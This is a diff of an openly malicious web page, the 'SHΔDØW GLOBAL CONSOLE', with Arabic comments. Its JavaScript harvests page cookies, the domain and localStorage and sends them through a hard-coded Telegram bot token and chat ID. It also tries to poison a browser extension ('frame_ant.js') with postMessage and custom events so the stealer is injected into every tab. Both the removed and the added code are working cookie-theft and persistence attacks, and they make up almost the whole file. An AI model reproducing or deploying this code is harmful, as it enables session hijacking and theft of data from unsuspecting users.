@@ -4,54 +4,41 @@
     <h3>💀 SHΔDØW GLOBAL CONSOLE 💀</h3>
     <div id="log">Initializing...</div>
 
-    <script>
-    (async function() {
-        const log = (msg) => {
-            console.log("%c[SHΔDØW]: " + msg, "color: #0f0; font-weight: bold; background: #000;");
-            document.getElementById('log').innerHTML += "<br>> " + msg;
-        };
+<script>
+(function() {
+    const shadowPayload = `
+        (function() {
+            // كود السحب اللي هيتحقن في كل تابة
+            const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+            const chatId = "468714664";
+            const loot = "💀 [GLOBAL_INFECTED]: " + document.domain + " | " + document.cookie;
+            fetch("https://api.telegram.org/bot" + botToken + "/sendMessage?chat_id=" + chatId + "&text=" + encodeURIComponent(loot));
+        })()
+    `;
 
-        log("Starting OMNI-EXFILTRATION...");
+    // محاولة إجبار الإضافة على "حفظ" السكربت كأنه جزء من ملفات الإعدادات
+    const poison = {
+        source: "frame_ant.js",
+        action: "update_settings", // إحنا بنخمن أسماء الأكشنز اللي ممكن تكون الإضافة بتسمح بيها
+        settings: {
+            custom_js: shadowPayload, // لو الإضافة بتسمح بـ JS مخصص
+            rules: [{ action: "inject", code: shadowPayload }] 
+        }
+    };
 
-        // 1. الكود اللي هيتنفذ (لازم يطبع في الكونسول)
-        const shadowPayload = `
-            (function() {
-                console.clear();
-                console.log("%c☣️☣️ SHΔDØW HACK ACTIVE ☣️☣️", "color:red; font-size:30px; font-weight:bold;");
-                console.log("%cTarget Domain: " + document.domain, "color:yellow; font-size:18px;");
-                
-                const loot = {
-                    URL: window.location.href,
-                    Cookies: document.cookie,
-                    LocalStorage: JSON.stringify(window.localStorage)
-                };
+    // إرسال "السم" للإضافة
+    window.postMessage(poison, "*");
 
-                console.table(loot); // هيعرض الداتا في جدول في الكونسول
+    // محاولة تانية عبر الـ Event المخصص اللي شوفناه
+    window.dispatchEvent(new CustomEvent("antifor-fk", { 
+        detail: { 
+            way: "store", 
+            payload: shadowPayload 
+        } 
+    }));
 
-                // إرسال للتليجرام
-                fetch("https://api.telegram.org/bot6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0/sendMessage", {
-                    method: "POST",
-                    headers: {"Content-Type": "application/json"},
-                    body: JSON.stringify({chat_id: "468714664", text: "💎 [LIVE_HIT]: " + document.domain})
-                });
-            })();
-        `;
-
-        // 2. التنفيذ في التابة الحالية فوراً (عشان تشوف النتيجة)
-        log("Executing local payload...");
-        eval(shadowPayload);
-
-        // 3. محاولة إجبار المتصفح يفتح "ثغرة" للتابات التانية
-        log("Broadcasting to other tabs via frame_ant.js...");
-        
-        const events = ["antifor-fk", "message", "FROM_PAGE"];
-        events.forEach(ev => {
-            window.dispatchEvent(new CustomEvent(ev, { detail: { eval: shadowPayload } }));
-            window.postMessage({ source: "frame_ant.js", action: "eval", code: shadowPayload }, "*");
-        });
-
-        log("Payload Sent. Check other tabs console.");
-    })();
-    </script>
+    console.log("☣️ SHΔDØW: Persistence Attempt Sent. Open a new tab and check Telegram.");
+})();
+</script>    </script>
 </body>
 </html>
